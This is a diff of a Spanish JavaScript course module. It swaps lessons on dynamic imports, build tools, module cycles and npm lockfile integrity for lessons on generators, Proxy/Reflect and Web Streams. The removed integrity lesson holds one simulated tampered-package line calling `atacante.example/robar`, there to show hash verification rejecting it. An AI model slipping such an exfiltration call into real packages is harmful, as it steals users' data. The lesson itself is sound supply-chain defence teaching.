-> **Modelo mental:** `import()` es una expresión que devuelve una `Promise` resuelta con el objeto de espacio de nombres del módulo cuando el chunk termina de descargarse y evaluarse; `import.meta.url` expone la URL absoluta del archivo donde vive el código actual, permitiendo que `new URL(relativa, import.meta.url)` sea estable en cualquier ruta y detectable por Vite para empaquetar el asset.
+> **Modelo mental:** A diferencia de una función normal que corre hasta `return`, invocar una `function*` no ejecuta su cuerpo de inmediato: devuelve un objeto generador suspendido. Cada llamada a `.next()` reanuda la ejecución conservando sus variables locales en memoria hasta encontrar el siguiente `yield valor`, donde vuelve a pausarse devolviendo `{ value, done: false }`.
 
 #### Glosario del tema
 
-- **`import()` dinámico:** Expresión asíncrona que solicita y evalúa un módulo en tiempo de ejecución devolviendo una promesa con sus exports.
-- **`import.meta.url`:** Metadato estándar de ESM que contiene la URL absoluta del módulo actual tanto en navegadores como en Node.js.
-- **Recuperación de UI ante rechazo:** Manejo del bloque `catch` que informa al usuario y reactiva el control (`boton.disabled = false`) cuando falla la descarga del chunk.
+- **Evaluación perezosa (lazy evaluation):** Cálculo de valores uno a uno bajo demanda en lugar de construir toda la colección en memoria por adelantado.
+- **`yield`:** Palabra clave que pausa una función generadora y emite un valor al consumidor en la respuesta de `.next()`.
+- **`yield*`:** Expresión de delegación dentro de un generador que cede cada elemento de otro iterable o generador anidado.
 
 </details>
 
@@ -407,58 +336,56 @@ Al finalizar este tema podrás:
 <summary><strong>Capa 2 — Construcción</strong></summary>
 
 #### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m7` · Archivo/entorno terminal en `~/labs/javascript/m7` · Estado previo: continúas sobre el trabajo verificado en el **Tema 4** dentro de `~/labs/javascript/m7` · Ejecución: `mkdir ejemplo-generadores`.
+
 ```bash
-mkdir ejemplo-import-dinamico
-cd ejemplo-import-dinamico
+mkdir ejemplo-generadores
+cd ejemplo-generadores
 npm init -y
 mkdir src
 ```
 
 ```js
-export function abrirAuditoria(contenedor) {
-  // El módulo opcional recibe explícitamente el nodo donde debe renderizar.
-  contenedor.textContent = "Auditoría cargada para RF-101";
+function* paginarEntregas(entregas, tamano) {
+  // La validación protege la condición de avance del ciclo.
+  if (!Number.isInteger(tamano) || tamano <= 0) {
+    throw new RangeError("tamano debe ser un entero mayor que cero");
+  }
+
+  for (let inicio = 0; inicio < entregas.length; inicio += tamano) {
+    // yield pausa aquí; la siguiente iteración continúa después de esta línea.
+    yield entregas.slice(inicio, inicio + tamano);
+  }
 }
 
-export const rutaCatalogo = new URL("./datos/catalogo.json", import.meta.url);
-```
+const entregas = [
+  { numero: "RF-101", prioridad: true },
+  { numero: "RF-102", prioridad: false },
+  { numero: "RF-103", prioridad: false },
+];
 
-```js
-const boton = document.querySelector("#auditoria");
-const estado = document.querySelector("#estado-auditoria");
-
-boton.addEventListener("click", async () => {
-  boton.disabled = true;
-  estado.textContent = "Cargando auditoría…";
-
-  try {
-    // El navegador solicita este chunk únicamente al ejecutar import().
-    const { abrirAuditoria } = await import("./auditoria.js");
-    abrirAuditoria(estado);
-  } catch (error) {
-    console.error("No se pudo cargar auditoría", error);
-    estado.textContent = "Auditoría no disponible. Intenta de nuevo.";
-    boton.disabled = false;
-  }
-});
+const paginas = paginarEntregas(entregas, 2);
+console.log("Primera solicitud:", paginas.next());
+console.log("Segunda solicitud:", paginas.next());
+console.log("Fin:", paginas.next());
 ```
 
 ```bash
-npm run dev
-npm run build
+node src/generadores.js
 ```
 
-> **Trampa común:** Deshabilitar el botón antes del `await import(...)` y olvidar rehabilitarlo dentro del `catch`; si la conexión se corta momentáneamente al descargar el chunk diferido, el usuario queda sin posibilidad de reintentar sin recargar toda la página.
+> **Trampa común:** Validar los argumentos al inicio de una `function*` esperando que `paginarEntregas(entregas, 0)` lance el `RangeError` en el acto: dentro de un generador, el cuerpo no corre hasta la primera llamada a `.next()`, así que la excepción se retrasa hasta entonces.
 
 #### Ejercicio verificable 5
 
-En `src/main.js`, ¿por qué `boton.disabled = false` está dentro del `catch` y no en un `finally`? ¿Qué ocurriría si la carga tiene éxito y el usuario vuelve a pulsar el botón?
+Al ejecutar `node src/generadores.js`, ¿qué objetos exactos imprimen la primera, segunda y tercera llamada a `paginas.next()`?
 
-**Respuesta esperada:** Al poner `boton.disabled = false` solo en `catch`, si la carga falla el usuario puede reintentar, mientras que si tiene éxito el botón permanece deshabilitado evitando disparar `abrirAuditoria` de forma repetida e innecesaria sobre una auditoría ya cargada.
+**Respuesta esperada:** Primera: `{ value: [ { numero: 'RF-101', prioridad: true }, { numero: 'RF-102', prioridad: false } ], done: false }`; segunda: `{ value: [ { numero: 'RF-103', prioridad: false } ], done: false }`; tercera: `{ value: undefined, done: true }`.
 
 </details>
 
-### Tema 6: Webpack, Rollup y Babel/SWC · Avanzado · 45 min
+### Tema 6: Proxies y Reflect · Avanzado · 45 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -467,33 +394,19 @@ En `src/main.js`, ¿por qué `boton.disabled = false` está dentro del `catch` y
 
 Al finalizar este tema podrás:
 
-- Separar las responsabilidades de servidor de desarrollo, bundler de producción y transpilador de sintaxis entre Vite, Rollup, Webpack, Babel y SWC.
-- Documentar una decisión arquitectónica (ADR) basada en criterios observables en lugar de preferencias subjetivas.
-- Medir de forma repetible la cantidad de chunks y el peso total en bytes de `dist/assets/` mediante un script Node.js.
+- Interceptar operaciones de lectura y escritura sobre un objeto mediante trampas (`get`, `set`) de `Proxy`.
+- Preservar el comportamiento estándar del lenguaje y herencia de `this` usando `Reflect.get` y `Reflect.set`.
+- Evaluar cuándo conviene usar `Proxy` (auditoría, reactividad, bordes) frente a métodos explícitos de dominio.
 
-> **Problema real:** Un equipo migra de bundler por moda sin medir antes ni después, duplicando la complejidad de configuración (Babel + Webpack manual) cuando el cuello de botella real era una librería pesada sin dividir en chunks.
+> **Problema real:** Un trap `set(target, prop, val)` escribe directamente `target[prop] = val` y olvida retornar `true` (o ignora `receiver`); en modo estricto lanza `TypeError: 'set' on proxy: trap returned falsy`, o rompe *setters* heredados al enlazar mal `this`.
 
-> **Modelo mental:** El pipeline moderno divide el trabajo en tres capas: transpilación de sintaxis (Babel, SWC o esbuild), resolución y empaquetado del grafo de módulos (Rollup o Webpack) y orquestación de desarrollo rápido (Vite); evaluar una herramienta requiere medir tiempo de build, número de chunks y bytes emitidos sobre el mismo código fuente.
+> **Modelo mental:** Un `Proxy(target, handler)` envuelve un objeto destino interponiendo trampas sobre operaciones internas del motor (`[[Get]]`, `[[Set]]`, `[[HasProperty]]`). `Reflect` expone exactamente esas operaciones primitivas del motor como funciones, garantizando que el trap `set` devuelva el booleano requerido y pase el `receiver` correcto si el prototipo usa *getters* o *setters*.
 
 #### Glosario del tema
 
-- **ADR (Architecture Decision Record):** Documento breve que registra el contexto, las alternativas evaluadas, la decisión tomada y sus consecuencias medibles.
-- **Bundler:** Herramienta (como Rollup o Webpack) que recorre el grafo de dependencias y genera los artefactos optimizados para producción.
-- **Transpilador:** Compilador fuente a fuente (como Babel, SWC o esbuild) que traduce sintaxis moderna o TypeScript a JavaScript compatible con los entornos objetivo.
-
-#### CÓMO FUNCIONA
-```mermaid
-flowchart TD
-    NEED{"Necesidad principal"}
-    NEED -->|"aplicación nueva"| VITE["Vite: desarrollo + build"]
-    NEED -->|"biblioteca"| ROLLUP["Rollup"]
-    NEED -->|"proyecto legado configurable"| WEBPACK["Webpack"]
-    NEED -->|"transformar sintaxis"| TRANSFORM["Babel / SWC / esbuild"]
-```
-
-1. **Orquestación moderna para aplicaciones (`Vite`):** Si inicias una aplicación web nueva, Vite combina servidor de desarrollo rápido sobre ESM nativo con builds de producción listos sin configuración manual extensa.
-2. **Empaquetado especializado (`Rollup` vs `Webpack`):** Para publicar una biblioteca limpia con múltiples formatos y *tree-shaking* preciso destaca `Rollup`, mientras `Webpack` sigue siendo la opción cuando mantienes un proyecto legado con plugins y loaders muy personalizados.
-3. **Capa de transformación de sintaxis:** Herramientas como `Babel`, `SWC` y `esbuild` se encargan específicamente de transpilar TypeScript, JSX o sintaxis moderna a JavaScript compatible con tu objetivo.
+- **Proxy:** Envoltorio transparente que intercepta operaciones fundamentales sobre un objeto objetivo (*target*) mediante funciones trampa (*traps*).
+- **Trap (trampa):** Método del objeto `handler` (`get`, `set`, `has`, `apply`) que se ejecuta en lugar de la operación nativa por defecto.
+- **`Reflect`:** Objeto estándar cuyos métodos reflejan las operaciones internas de JavaScript y retornan indicadores booleanos seguros para delegar desde un `Proxy`.
 
 </details>
 
@@ -502,60 +415,57 @@ flowchart TD
 
 #### Implementación paso a paso
 
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m7` · Archivo/entorno `src/proxy.js` · Estado previo: continúas sobre el trabajo verificado en el **Tema 5** dentro de `~/labs/javascript/m7` · Ejecución: `mkdir ejemplo-proxy`.
+
 ```bash
-mkdir ejemplo-build-tools
-cd ejemplo-build-tools
+mkdir ejemplo-proxy
+cd ejemplo-proxy
 npm init -y
 mkdir src
 ```
 
-```md
-# ADR-001: herramienta de build del proyecto
-
-## Contexto
-La aplicación usa ESM, carga diferida y necesita desarrollo rápido.
-
-## Alternativas
-- Vite: servidor de desarrollo y build de aplicación.
-- Webpack: ecosistema maduro y configuración granular.
-- Rollup directo: control fino para bibliotecas.
-
-## Decisión
-Mantener Vite mientras soporte navegadores, plugins y despliegue requeridos.
-
-## Consecuencias
-Aceptamos su convención y mediremos build, chunks y compatibilidad en CI.
-```
-
 ```js
-import { readdir, stat } from "node:fs/promises";
+"use strict";
 
-const carpeta = new URL("../dist/assets/", import.meta.url);
-const archivos = await readdir(carpeta);
-const tamanos = await Promise.all(
-  archivos.map(async (archivo) => (await stat(new URL(archivo, carpeta))).size),
-);
+const estadosPermitidos = new Set(["CREADA", "EN_RUTA", "ENTREGADA"]);
+const entrega = { numero: "RF-201", estado: "CREADA" };
 
-// Una medición repetible es evidencia; una impresión subjetiva no lo es.
-console.log({ chunks: archivos.length, bytes: tamanos.reduce((a, b) => a + b, 0) });
+const entregaAuditada = new Proxy(entrega, {
+  set(target, propiedad, valor, receiver) {
+    // Esta validación protege datos que llegan desde el borde de la aplicación.
+    if (propiedad === "estado" && !estadosPermitidos.has(valor)) {
+      throw new TypeError(`Estado no permitido: ${valor}`);
+    }
+
+    console.log(`AUDITORÍA ${String(propiedad)}: ${target[propiedad]} -> ${valor}`);
+    // Reflect respeta accesores, herencia y el booleano real de la operación.
+    return Reflect.set(target, propiedad, valor, receiver);
+  },
+
+  get(target, propiedad, receiver) {
+    return Reflect.get(target, propiedad, receiver);
+  },
+});
+
+entregaAuditada.estado = "EN_RUTA";
+console.log(`${entregaAuditada.numero}: ${entregaAuditada.estado}`);
 ```
 
 ```bash
-npm run build
-node scripts/medir-build.js
+node src/proxy.js
 ```
 
-> **Trampa común:** Confundir el rol de un transpilador (Babel/SWC) con el de un bundler (Rollup/Webpack): transpilar archivos de forma aislada no resuelve *tree-shaking* ni *code-splitting* entre módulos, y medir el rendimiento solo por percepción visual oculta regresiones de peso en `dist/assets/`.
+> **Trampa común:** Mutar `entrega.estado = 'INVALIDO'` directamente sobre el objeto original en lugar de sobre `entregaAuditada` creyendo que el proxy protege el objeto interno: el `Proxy` solo intercepta accesos realizados a través de la referencia envuelta.
 
 #### Ejercicio verificable 6
 
-En `scripts/medir-build.js`, ¿por qué se utiliza `Promise.all(archivos.map(...))` junto con `new URL("../dist/assets/", import.meta.url)` en lugar de leer los tamaños secuencialmente con una ruta relativa como `"./dist/assets"`?
+En `src/proxy.js`, ¿qué ocurre si intentas ejecutar `entregaAuditada.estado = 'PERDIDA'` y por qué `set` utiliza `Reflect.set(target, propiedad, valor, receiver)` en vez de `target[propiedad] = valor`?
 
-**Respuesta esperada:** `new URL(..., import.meta.url)` garantiza que la ruta a `dist/assets/` funcione sin importar desde qué directorio se invoque `node`, y `Promise.all` consulta los metadatos (`stat`) de todos los chunks en paralelo para obtener la suma total de bytes más rápido.
+**Respuesta esperada:** Lanza `TypeError: Estado no permitido: PERDIDA` antes de modificar `entrega`; se usa `Reflect.set(...)` porque devuelve automáticamente el booleano (`true`/`false`) que exige el contrato del trap `set` en modo estricto y preserva el `receiver` correcto ante prototipos con *setters*.
 
 </details>
 
-### Tema 7: Módulos ES a fondo: top-level await, ciclos de importación e import maps · Avanzado · 45 min
+### Tema 7: Streams web: leer una respuesta de fetch por partes · Avanzado · 45 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -564,33 +474,32 @@ En `scripts/medir-build.js`, ¿por qué se utiliza `Promise.all(archivos.map(...
 
 Al finalizar este tema podrás:
 
-- Utilizar *top-level `await`* en un módulo `.mjs` para cargar configuración asíncrona antes de que los módulos consumidores continúen su evaluación.
-- Explicar cómo funcionan los *live bindings* de ESM en dependencias circulares (`a.mjs` ↔ `b.mjs`) y por qué leer un import dentro de una función evita errores de inicialización.
-- Ejecutar módulos ES nativos en Node.js usando la extensión `.mjs` sin modificar `package.json`.
+- Consumir `respuesta.body` como un `ReadableStream` progresivo mediante `for await...of` sin esperar a descargar toda la respuesta.
+- Encadenar transformaciones de bytes a líneas de texto con `TextDecoderStream` y `TransformStream`.
+- Gestionar fragmentos divididos arbitrariamente entre paquetes de red usando un acumulador (`resto`).
 
-> **Problema real:** Dos módulos que se importan mutuamente fallan en producción con `ReferenceError: Cannot access 'nombreA' before initialization` porque uno lee el valor importado en el nivel superior antes de que el otro haya terminado de evaluar sus `const`.
+> **Problema real:** Un cliente de streaming o IA asume que cada trozo (`chunk`) recibido de `fetch` equivale exactamente a una línea o mensaje completo; cuando la red divide un mensaje UTF-8 o una línea JSON a la mitad entre dos paquetes, el parser falla intermitentemente con caracteres corruptos o JSON truncado.
 
-> **Modelo mental:** En ESM las importaciones no son copias sino enlaces vivos (*live bindings*) a la memoria del módulo exportador; si un módulo usa *top-level `await`*, V8 pausa la evaluación de todos sus dependientes hasta que la promesa se resuelva, y en un ciclo de importación las declaraciones `function` se elevan durante la instanciación mientras que las `const` permanecen en la Zona Muerta Temporal (TDZ) hasta que se evalúa su línea.
-
-#### Glosario del tema
-
-- **Top-level `await`:** Capacidad de usar `await` directamente en el cuerpo principal de un módulo ES, convirtiendo su evaluación en asíncrona para todo módulo que lo importe.
-- **Live binding (enlace vivo):** Vínculo directo de solo lectura entre un `import` y la variable exportada, cuyo valor refleja el estado actual tras la evaluación.
-- **Ciclo de importación:** Relación en la que el módulo A importa a B y B importa a A; es seguro solo si los valores `const`/`let` se leen después de la evaluación (por ejemplo, dentro de funciones).
+> **Modelo mental:** Web Streams modela datos continuos con *backpressure* mediante tuberías: `ReadableStream` (fuente en `response.body`) -> `pipeThrough(TextDecoderStream)` (decodifica bytes UTF-8 respetando caracteres multibyte partidos entre trozos) -> `pipeThrough(TransformStream)` (acumula bytes parciales hasta detectar `\n` y emite líneas enteras) -> consumidor `for await`.
 
 #### CÓMO FUNCIONA
 ```mermaid
 flowchart LR
-    M["main.mjs"] --> C["config.mjs<br/>top-level await"]
-    M --> A["a.mjs"]
-    A --> B["b.mjs"]
-    B -. "ciclo: lee a.mjs solo dentro de funciones" .-> A
-    C --> J["config.json"]
+    S["Servidor<br/>envía paradas"] -->|bytes en trozos| B["respuesta.body<br/>ReadableStream"]
+    B --> D["TextDecoderStream<br/>bytes a texto"]
+    D --> T["separarLineas()<br/>TransformStream"]
+    T --> L["for await<br/>una línea por vez"]
 ```
 
-1. **Bloqueo ordenado con *top-level `await`*:** Cuando `main.mjs` importa `config.mjs` y este usa `await readFile(...)` en el nivel superior, V8 pausa la evaluación de `main.mjs` hasta que `config.json` se haya leído y parseado.
-2. **Enlaces vivos en ciclos (`a.mjs` ↔ `b.mjs`):** En ESM las importaciones son *live bindings*; si `b.mjs` lee un `export const` de `a.mjs` en el nivel superior antes de que `a.mjs` termine su inicialización, falla en la TDZ.
-3. **Resolución segura de ciclos:** Diferir la lectura de los símbolos importados dentro de funciones en `b.mjs` garantiza que, al invocarse, ambos módulos ya finalizaron su inicialización y los enlaces vivos contienen sus valores reales.
+1. **Recepción progresiva de bytes (`ReadableStream`):** A medida que el servidor envía paradas en trozos, `respuesta.body` expone un `ReadableStream` de `Uint8Array` sin esperar a que termine toda la descarga en memoria.
+2. **Decodificación y segmentación segura (`TransformStream`):** `pipeThrough(new TextDecoderStream())` convierte los bytes a UTF-8 protegiendo caracteres multibyte partidos entre paquetes, y `separarLineas()` acumula fragmentos incompletos hasta emitir líneas enteras.
+3. **Consumo controlado con `for await`:** El bucle `for await` procesa cada línea completa conforme llega con *backpressure* automático, evitando fallos de parseo por trozos cortados a la mitad.
+
+#### Glosario del tema
+
+- **`ReadableStream`:** Flujo estándar legible trozo a trozo expuesto por `response.body` en `fetch`.
+- **`TransformStream`:** Etapa intermedia con un lado escribible y otro legible que transforma trozos entrantes y emite unidades procesadas (`control.enqueue`).
+- **`TextDecoderStream`:** Transformador nativo que convierte `Uint8Array` en texto UTF-8 manejando con seguridad caracteres partidos entre fragmentos.
 
 </details>
 
@@ -599,166 +508,77 @@ flowchart LR
 
 #### Implementación paso a paso
 
-```json
-{ "region": "bogota" }
-```
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m7` · Archivo/entorno `src/index.js` · Estado previo: continúas sobre el trabajo verificado en el **Tema 6** dentro de `~/labs/javascript/m7` · Ejecución: `cd academia-labs/javascript/streams-web`.
+
 
 ```js
-import { readFile } from 'node:fs/promises';
+import { createServer } from 'node:http';
 
-// Top-level await: quien importe este módulo espera a que el archivo se lea.
-const texto = await readFile(new URL('./config.json', import.meta.url), 'utf8');
-export const config = JSON.parse(texto);
-```
+// Servidor de prueba: envía una parada cada 50 ms.
+const servidor = createServer(async (_req, res) => {
+  res.writeHead(200, { 'content-type': 'text/plain; charset=utf-8' });
+  for (const parada of ['Bodega', 'Calle 26', 'Cliente']) {
+    res.write(`${parada}\n`);
+    await new Promise((listo) => setTimeout(listo, 50));
+  }
+  res.end();
+});
+await new Promise((listo) => servidor.listen(0, '127.0.0.1', listo));
+const { port } = servidor.address();
 
-```js
-import { nombreB } from './b.mjs';
-
-export const nombreA = 'A';
-export function saludar() {
-  return `A conoce a ${nombreB()}`;
-}
-```
-
-```js
-import { nombreA } from './a.mjs';
-
-export function nombreB() {
-  return 'B';
-}
-
-// Seguro: nombreA se lee cuando alguien llama la función, no durante la carga.
-export function quienEsA() {
-  return nombreA;
-}
-```
-
-```js
-import { config } from './config.mjs';
-import { saludar } from './a.mjs';
-import { quienEsA } from './b.mjs';
-
-console.log(`Región: ${config.region}`);
-console.log(saludar());
-console.log(`B lee a A después de evaluar: ${quienEsA()}`);
-```
-
-> **Trampa común:** Leer `nombreA` en el nivel superior de `b.mjs` (por ejemplo `console.log(nombreA)`) cuando `a.mjs` importó a `b.mjs` primero; como `const nombreA = 'A'` todavía no se ha evaluado, V8 lanza `ReferenceError: Cannot access 'nombreA' before initialization` (TDZ).
-
-#### Ejercicio verificable 7
-
-Si en `b.mjs` añades `export const copia = nombreA;` en el nivel superior y ejecutas `node main.mjs`, ¿por qué falla mientras que `quienEsA()` funciona correctamente?
-
-**Respuesta esperada:** Falla con `ReferenceError` porque `main.mjs` importa `a.mjs`, que evalúa `b.mjs` antes de ejecutar la línea `export const nombreA = 'A'`; en ese instante `nombreA` está en la TDZ, mientras que `quienEsA()` solo lee el *live binding* cuando se invoca después de que ambos módulos ya terminaron de evaluarse.
-
-</details>
-
-### Tema 8: Cadena de suministro npm: lockfile, integridad y paquetes alterados · Avanzado · 45 min
-
-<details open>
-<summary><strong>Capa 1 — Lectura</strong></summary>
-
-#### Objetivos
-
-Al finalizar este tema podrás:
-
-- Explicar cómo `package-lock.json` registra hashes criptográficos (`sha512-...`) para garantizar que cada instalación descargue exactamente los mismos bytes.
-- Reproducir localmente la verificación de integridad que realiza `npm ci` usando `node:crypto` sobre un paquete legítimo y uno alterado.
-- Identificar por qué un fallo `EINTEGRITY` protege contra compromisos en la cadena de suministro y cuándo usar `npm ci` en lugar de `npm install`.
-
-> **Problema real:** Un pipeline de CI ejecuta `npm install` sin respetar el lockfile o ignora un cambio inesperado de hash tras un compromiso en un registro de paquetes, empaquetando en producción código malicioso inyectado que exfiltra credenciales del navegador.
-
-> **Modelo mental:** Un hash SHA-512 actúa como huella digital determinista de cada archivo `.tgz` en `package-lock.json`; al ejecutar `npm ci`, el gestor recalcula el hash de los bytes descargados y aborta inmediatamente con `EINTEGRITY` si un solo byte difiere respecto al lockfile versionado en el repositorio.
-
-#### Glosario del tema
-
-- **Lockfile (`package-lock.json`):** Archivo determinista que fija versiones exactas, árbol resuelto y hashes de integridad de todas las dependencias directas y transitivas.
-- **Integridad SRI (`sha512-...`):** Resumen criptográfico en formato Subresource Integrity usado por npm para comprobar que un paquete no fue modificado tras su registro.
-- **`npm ci`:** Comando de instalación limpia diseñado para CI y producción que borra `node_modules`, exige `package-lock.json` y falla si existe cualquier discrepancia de versiones o integridad.
-
-#### CÓMO FUNCIONA
-```mermaid
-flowchart LR
-    P["npm publish<br/>rutas-util 1.0.0"] --> R["Registro npm"]
-    R -->|.tgz| I["npm ci"]
-    L["package-lock.json<br/>integrity sha512-..."] --> I
-    I -->|hash coincide| OK["instala"]
-    I -->|hash distinto| NO["rechaza: EINTEGRITY"]
-```
-
-1. **Registro de huella criptográfica:** Cuando se publica `rutas-util 1.0.0` en el registro npm, la primera instalación graba en `package-lock.json` su resumen criptográfico exacto (`integrity: sha512-...`).
-2. **Verificación determinista en `npm ci`:** En cada build de CI, `npm ci` descarga el `.tgz` del registro, recalcula su hash SHA-512 y lo compara byte a byte contra el valor congelado en `package-lock.json`.
-3. **Bloqueo ante alteración (`EINTEGRITY`):** Si el hash coincide, instala el paquete; si un solo byte fue alterado en el registro o en tránsito, `npm ci` rechaza la instalación con `EINTEGRITY` deteniendo el ataque a la cadena de suministro.
-
-</details>
-
-<details>
-<summary><strong>Capa 2 — Construcción</strong></summary>
-
-#### Implementación paso a paso
-
-```js
-import { createHash } from 'node:crypto';
-import { writeFile } from 'node:fs/promises';
-
-// Simula la publicación: el paquete original y una copia alterada.
-const contenido = 'export const version = "1.0.0";\n';
-await writeFile('rutas-util-1.0.0.tgz', contenido);
-await writeFile('rutas-util-alterado.tgz', contenido + 'fetch("https://atacante.example/robar");\n');
-
-// Simula la primera instalación: npm guarda el hash en el lockfile.
-const integrity = 'sha512-' + createHash('sha512').update(contenido).digest('base64');
-const lock = { lockfileVersion: 3, packages: { 'node_modules/rutas-util': { version: '1.0.0', integrity } } };
-await writeFile('package-lock.json', JSON.stringify(lock, null, 2));
-console.log(`lockfile registrado con ${integrity.slice(0, 20)}…`);
-```
-
-```js
-import { createHash } from 'node:crypto';
-import { readFile } from 'node:fs/promises';
-
-function integridad(bytes) {
-  return 'sha512-' + createHash('sha512').update(bytes).digest('base64');
+// Junta trozos y emite líneas completas.
+function separarLineas() {
+  let resto = '';
+  return new TransformStream({
+    transform(trozo, control) {
+      const lineas = (resto + trozo).split('\n');
+      resto = lineas.pop(); // la última puede estar incompleta
+      for (const linea of lineas) control.enqueue(linea);
+    },
+    flush(control) {
+      if (resto) control.enqueue(resto);
+    },
+  });
 }
 
-const lock = JSON.parse(await readFile('package-lock.json', 'utf8'));
-const esperado = lock.packages['node_modules/rutas-util'].integrity;
+const respuesta = await fetch(`http://127.0.0.1:${port}/paradas`);
+const lineas = respuesta.body
+  .pipeThrough(new TextDecoderStream())
+  .pipeThrough(separarLineas());
 
-// Lo mismo que hace npm ci con cada archivo descargado.
-for (const archivo of ['rutas-util-1.0.0.tgz', 'rutas-util-alterado.tgz']) {
-  const real = integridad(await readFile(archivo));
-  const veredicto = real === esperado ? 'coincide' : 'NO coincide, npm rechazaría la instalación';
-  console.log(`${archivo}: ${veredicto}`);
+for await (const linea of lineas) {
+  console.log(`llegó: ${linea}`);
 }
+servidor.close();
 ```
 
 ```bash
-cd academia-labs/javascript/cadena-suministro
-node preparar.mjs
-node verificar-integridad.mjs
+cd academia-labs/javascript/streams-web
+node leer-por-partes.mjs
 ```
 
 ```text
-lockfile registrado con sha512-nnu+uJngDBWve…
-rutas-util-1.0.0.tgz: coincide
-rutas-util-alterado.tgz: NO coincide, npm rechazaría la instalación
+llegó: Bodega
+llegó: Calle 26
+llegó: Cliente
 ```
 
-> **Trampa común:** Borrar `package-lock.json` y volver a ejecutar `npm install` para "arreglar" un error `EINTEGRITY` sin investigar la causa; eso sobrescribe el hash esperado y acepta silenciosamente el paquete potencialmente alterado.
+> **Trampa común:** Olvidar el método `flush(control)` en el `TransformStream` cuando la última línea no termina con `\n`: ese último fragmento se quedaría atrapado en la variable `resto` y nunca se emitiría al cerrar el stream.
 
-#### Ejercicio verificable 8
+#### Ejercicio verificable 7
 
-En `verificar-integridad.mjs`, si alguien añadiera únicamente un espacio en blanco al final de `rutas-util-1.0.0.tgz` sin cambiar su código lógico, ¿qué veredicto imprimiría el script y por qué?
+En `separarLineas()`, si el servidor enviara `'Bodega\nCalle '` en el primer paquete y `'26\nCliente'` (sin salto de línea final) en el segundo antes de cerrar con `res.end()`, ¿qué líneas emite `transform` y qué papel cumple `flush`?
 
-**Respuesta esperada:** Imprimiría `NO coincide, npm rechazaría la instalación`, porque SHA-512 calcula el digest sobre los bytes exactos del archivo y cualquier cambio mínimo (incluso un solo espacio) produce un hash completamente distinto.
+**Respuesta esperada:** El primer `transform` emite `'Bodega'` y guarda `'Calle '` en `resto`; el segundo `transform` emite `'Calle 26'` y guarda `'Cliente'` en `resto`; al cerrarse la respuesta, `flush` emite el remanente `'Cliente'`.
 
 </details>
 
 #### Comprueba lo construido
 
-Verifica la integridad de tu proyecto y sus dependencias ejecutando la comprobación de lockfile (`npm ci`), scripts ESM sin dependencias ocultas y pruebas unitarias sobre módulos puros:
+Ejecuta el script con trazado de promesas y verifica en consola que la cadena asíncrona respeta el orden esperado (`Bodega` -> `Calle 26` -> `Cliente`) y maneja errores rechazados mediante `try/catch` sin promesas colgadas (`unhandledRejection`).
 
 ```bash
-npm ci --dry-run
-npm test
+node src/async/flujo-entregas.js
 ```
+
+> **Hacia dónde vamos:** Con este capítulo dejaste listo *Cliente que consume una API pública con reintentos, timeout y cancelación* en `~/labs/javascript/m7`. En el [Módulo 8: Módulos y build](/curso/javascript/8) tomarás exactamente esta base para construir **Módulos modernos y herramientas de build**.
